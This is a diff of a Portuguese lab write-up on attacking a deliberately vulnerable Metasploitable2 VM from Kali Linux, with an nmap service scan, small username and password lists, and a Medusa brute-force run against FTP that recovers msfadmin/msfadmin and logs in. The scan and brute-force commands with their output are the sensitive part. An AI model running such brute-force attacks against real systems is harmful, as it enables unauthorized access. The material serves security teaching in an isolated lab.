@@ -6,11 +6,11 @@
 Nesse Laboratório, o objetivo é usar duas máquinas, com o intuito de simular um ataque pelo kali linux, com uma máquina vulnerável que é a metasploitable2.
 
 Antes de tudo é necessário baixar as duas imagens das respectivas ISOs para começar o laboratório, o ambiente utilizado para criar as máquinas virtuais será o VirtualBox, depois de instalarmos as duas máquinas no VirtualBox, precisamos fazer algo necessário para tornar o ataque possível, deixar as duas máquinas na mesma rede, para que possam comunicar entre si. Para isso, deve-se ir em configurações no VirtualBox, em
-Rede, logo na opção de Adaptador1, escolher a opção de placa de rede exclusiva para hospedeiro9host-only), isso para as duas máquinas, assim possibilitando a comunicação entre as duas máquinas. Para verificar se estão comunicando entre si deve ser realizado o seguinte comando:
+Rede, logo na opção de Adaptador1, escolher a opção de placa de rede exclusiva para hospedeiro(host-only), isso para as duas máquinas, assim possibilitando a comunicação entre as duas máquinas. Para verificar se estão comunicando entre si deve ser realizado o seguinte comando:
 
 `ping <ip_da_maquina_alvo>`
 
-No nosso cenário como temos o ip da máquina:
+No nosso cenário como temos o ip da máquina vulnerável:
 
 ```
 ping 192.168.1.3
@@ -21,19 +21,19 @@ Se como saída der que a maioria dos pacotes forem entregues significa que é po
 ## Reconhecimento
 
 Na vida real, um ataque não começa com a entrega de um payload no devido alvo, mas sim na etapa de reconhecimento do alvo. Como atacar um alvo em que você nem sabe o que têm de vulverável nele em questão?
-Então temos a ferramenta certa utilizada nesse caso, o `NMAP`, que de forma resumida é uma ferramenta com o objetivo de escanear quais serviços estão disponíveis da máquina e quais não estão. Como já é uma ferramenta que já está instalada no kali linux, já podemos utiliza-lá, para entender o que o nmap faz, com seus respectivos argumentos para que seja feito de forma correta conforme os parâmetros definidos, podemos utilizar o comando nmap -help ou man help.
+Então temos a ferramenta certa utilizada nesse caso, o `NMAP`, que de forma resumida é uma ferramenta com o objetivo de escanear quais serviços estão disponíveis da máquina e quais não estão. Como já é uma ferramenta que já está instalada no kali linux, já podemos utiliza-lá, para entender o que o nmap faz, com seus respectivos argumentos para que seja feito de forma correta conforme os parâmetros definidos, podemos utilizar o comando nmap ```-help``` ou ```man help```.
 
 Vamos escanear a máquina alvo para identificar quais serviços stão abertos, utilizando o seguinte comando no terminal:
 
 `nmap -v -sV 192.168.1.3`
 
-nmap executar o comando
+```nmap``` executar o comando.
 
-``-v``  habilita verbosidade aumentando as informações exibidas
+``-v``  habilita verbosidade, aumentando as informações exibidas.
 
 ``-Sv`` realiza detecção de versão dos serviços rodando nas portas abertas do alvo.
 
-192.168.1.3 ip da nossa máquina alvo
+```192.168.1.3``` ip da nossa máquina alvo.
 
 Como saida obtemos:
 ```
@@ -114,37 +114,38 @@ Nmap done: 1 IP address (1 host up) scanned in 12.02 seconds
 Raw packets sent: 1001 (44.028KB) | Rcvd: 1001 (40.120KB)
 ``
 ```
-O que podemos identifcar? que temos serviços que estão abertos, que serviram de possível exploração para o atacante em questão, como ftp, telnet, http ,mysql e etc. Certo, agora vamos imaginar da seguinte forma, o determinado atacante deseja acessar o serviço ftp, para realizar transferências de arquivos de sua máquina para a máquina alvo, podendo ser para vários objetivos, como implantar um backdoor ou enviar um payload. Mas para acessar tal serviço da máquina é preciso o nome do usuário e a senha do mesmo, imaginamos que o atacante está explorando u msistema real e vulnerável, em que não tenha a senha o que ele pode fazer? realizar brute force, ou seja, testar possibilidades de combinações para acessar tal serviço, algo que será feito no nosso lab.
+O que podemos identifcar? que temos serviços que estão abertos, que serviram de possível exploração para o atacante em questão, como ftp, telnet, http ,mysql e etc. Certo, agora vamos imaginar da seguinte forma, o determinado atacante deseja acessar o serviço ftp, para realizar transferências de arquivos de sua máquina para a máquina alvo, podendo ser para vários objetivos, como implantar um backdoor ou enviar um payload. Mas para acessar tal serviço da máquina é preciso o nome do usuário e a senha do mesmo, imaginamos que o atacante está explorando um sistema real e vulnerável, em que não tenha a senha o que ele pode fazer? realizar brute force, ou seja, testar possibilidades de combinações para acessar tal serviço, algo que será feito no nosso lab.
 
 Mas antes de tudo, em cenários que o atacante precisa documentar, a possibilidade de usuários e senhas em um ataque, vamos criar dois arquivos um para possíveis usuários e outros para possíveis senhas, que são comuns. 
 
 Da seguinte forma vamos executar os comandos:
 
-echo -e  "user\nmsfadmin\nadmin" > users.txt  
+```echo -e  "user\nmsfadmin\nadmin" > users.txt```  
 
-echo -e  "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+```echo -e  "123456\npassword\nqwerty\nmsfadmin" > pass.txt```
 
-echo mostra a linha de texto
+```echo``` mostra a linha de texto.
 
-“-e” habilita a interpretação de sequências de escape com barra invertida.
+```-e``` habilita a interpretação de sequências de escape com barra invertida.
 
-“>” salva a saída de um arquivo.
+```>``` salva a saída de um arquivo.
 
 Depois de criarmos os arquivos, agora podemos de fato mexer com a ferramenta. Para executarmos a medusa, vamos seguir o seguinte comando:
 
-medusa -h 192.168.1.3 -U users.txt -P pass.txt -M ftp -t 6
+```medusa -h 192.168.1.3 -U users.txt -P pass.txt -M ftp -t 6```
 
-medusa executando a ferramenta
+```medusa``` executando a ferramenta medusa.
 
--h mira no determinado ip
+```-h``` mira no determinado ip.
 
--U ler os nomes de usuários do arquivo especificado.
+```-U``` ler os nomes de usuários do arquivo especificado.
 
--P Ler as senhas especificadas no determinado arquivo
+```-P``` Ler as senhas especificadas no determinado arquivo.
 
--T total números de hosts que serão testados
+```-T``` total números de hosts que serão testados.
 
 A saída do comando fica:
+```
 
 Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks jmk@foofus.net
 
@@ -162,10 +163,11 @@ Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks jmk@foofus.ne
 2026-12-16 16:03:17 ACCOUNT CHECK: [ftp] Host: 192.168.1.3 (1 of 1, 0 complete) User: admin (3 of 3, 4 complete) Password: msfadmin (3 of 4 complete)
 2026-12-16 16:03:17 ACCOUNT CHECK: [ftp] Host: 192.168.1.3 (1 of 1, 0 complete) User: admin (3 of 3, 4 complete) Password: 123456 (4 of 4 complete)
 
+```
 O comando em questão, retorna para a gente um sequência de combinações feitas com um determinado nome e uma senha, se olharmos na linha 8, veremos que a conta foi achada, dada sucesso para usuário msfadmin e senha msfadmin.
 
 Agora que sabemos o usuário e a senha vamos testar, para logar no serviço FTP da máquina alvo:
-
+```
 ftp 192.168.1.3
 Connected to 192.168.1.3.
 220 (vsFTPd 2.3.4)
@@ -177,7 +179,7 @@ Remote system type is UNIX.
 Using binary mode to transfer files.
 ftp> exit
 421 Timeout.
-
+```
 Sucesso! Conseguimos logar na máquina alvo usando o serviço FTP, através da medusa.
 
 Conclusão
